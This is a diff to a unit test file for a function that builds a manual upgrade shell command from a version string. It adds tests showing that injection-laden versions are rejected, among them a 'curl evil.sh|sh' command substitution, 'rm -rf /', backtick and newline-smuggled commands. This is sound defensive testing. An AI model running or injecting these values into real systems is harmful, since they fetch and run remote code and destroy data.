@@ -98,7 +98,23 @@ describe('AUTOSTART_NOTES', () => {
 })
 
 describe('manualUpgradeCommand', () => {
-  const command = manualUpgradeCommand('1.2.3')
+  const command = manualUpgradeCommand('1.2.3') ?? ''
+
+  it.each(['1.2.3', '0.1.383', '1.2.3-rc.1', '1.2.3+abc_1'])('accepts the version %s', (v) => {
+    expect(manualUpgradeCommand(v)).toContain(`VERSION=${v}\n`)
+  })
+
+  it.each([
+    '',
+    '1.2.0$(curl evil.sh|sh)',
+    '1.2.0; rm -rf /',
+    '1.2.0 `id`',
+    '1.2.0\nsudo id',
+    '-1.2.0',
+    '../1.2.0',
+  ])('builds no command for the version %j, which is not a plain version token', (v) => {
+    expect(manualUpgradeCommand(v)).toBeNull()
+  })
 
   it('downloads the Linux build of the version for the host architecture from GitHub', () => {
     expect(command).toContain('VERSION=1.2.3')
